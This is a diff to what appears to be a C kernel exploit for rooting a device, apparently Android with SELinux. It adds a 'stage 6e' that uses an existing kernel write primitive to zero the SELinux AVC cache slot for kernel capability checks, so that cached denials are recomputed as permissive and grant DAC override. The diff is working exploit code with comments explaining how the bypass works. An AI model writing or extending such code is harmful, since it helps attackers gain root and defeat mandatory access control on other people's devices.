@@ -1137,6 +1137,17 @@ static const uint32_t s6_slots[S6_NSLOT] = {
 #define S6D_W1B_SLOT    0x780u   /* fresh lock for W1b (0x780..0x7F4) */
 #define S6D_W2_SLOT     0x870u   /* fresh lock for W2 (0x870..0x8E4) */
 #define S6D_STARTBIT    ((uint64_t)X27_TYPE_KERNEL)
+/* stage 6e: evict the stale AVC node for (kernel,kernel,capability).
+ * A capability check executed in kernel domain before the permissive_map was
+ * installed (e.g. by a kernel thread at boot) leaves an avc_entry with
+ * avd.allowed lacking CAP_DAC_OVERRIDE/READ_SEARCH and avd.flags=0.  Later
+ * checks hit that cached entry and are denied regardless of permissive_map.
+ * avc_lookup: slot = (ssid ^ (tsid<<2) ^ (tclass<<4)) & 0x1ff, head at
+ * avc_cache + slot*8; zeroing the head makes the next lookup a cache miss
+ * and security_compute_av() recomputes with the permissive bit set. */
+#define S6E_LOCK_SLOT   0x320u   /* free area: RC_MAGIC 0x300..0x310, RC_IDX 0x3F8 */
+#define S6E_CAP_HASH    ((X27_INIT_SID_KERNEL ^ (X27_INIT_SID_KERNEL << 2) ^ \
+                          (X27_SECCLASS_CAPABILITY << 4)) & 0x1ffu)
 
 static int g_root_mode = 0;
 static int g_root_leak = 0;
@@ -1237,6 +1248,7 @@ static void s6_build_payload(uint8_t *pg, uint64_t S) {
     s3_put_lock(pg, S, S6D_W1_SLOT, 0, 0);
     s3_put_lock(pg, S, S6D_W1B_SLOT, 0, 0);
     s3_put_lock(pg, S, S6D_W2_SLOT, 0, 0);
+    s3_put_lock(pg, S, S6E_LOCK_SLOT, 0, 0);
     {
         uint8_t *e = pg + S6D_EBM_OFF;
         memset(e, 0, 0x40);
@@ -1956,6 +1968,27 @@ static int s6d_stage(uint64_t S) {
     return 0;
 }
 
+/* stage 6e: zero avc_cache.slots[hash(kernel,kernel,capability)] so that the
+ * stale pre-permissive avc_entry for the capability class is dropped.  The
+ * next kernel-domain capability check (T's setgroups probe in s7 keyprep)
+ * recomputes the decision with permissive_map bit 679 set and re-caches a
+ * permissive entry which then also allows dac_override/dac_read_search. */
+static int s6e_flush_avc_cap(uint64_t S) {
+    uint32_t h = S6E_CAP_HASH;
+    uint64_t slot = X27_AVC_SLOTS + g_s6_slide + (uint64_t)h * 8;
+    printf("[s6e] AVC flush cap hash=%u slot=%#llx (pid-src sid=%u tclass=%u) "
+           "t=%llums\n", h, (unsigned long long)slot,
+           (unsigned)X27_INIT_SID_KERNEL, (unsigned)X27_SECCLASS_CAPABILITY,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    int rc = s6_do_round(S, S6E_LOCK_SLOT, slot - 8, 0, 0, 0, 0, NULL);
+    printf("[s6e] AVC_FLUSH slot=%#llx rc=%d t=%llums\n",
+           (unsigned long long)slot, rc,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    return rc;
+}
+
 /* stage 7 main side: collect shell session keyring -> T keyprep (creates K2,
  * describes children) -> main SEARCH/LINK shell keys into K2 -> T verify /data. */
 static int s7_stage(void) {
@@ -2273,6 +2306,11 @@ static int stage6_root(uint64_t S) {
         if (rc) return rc;
         rc = s6d_stage(S);
         printf("[s6d] stage rc=%d t=%llums\n", rc,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        if (rc) return rc;
+        rc = s6e_flush_avc_cap(S);
+        printf("[s6e] stage rc=%d t=%llums\n", rc,
                (unsigned long long)(now_ms() - g_t0));
         fflush(stdout);
         if (rc) return rc;
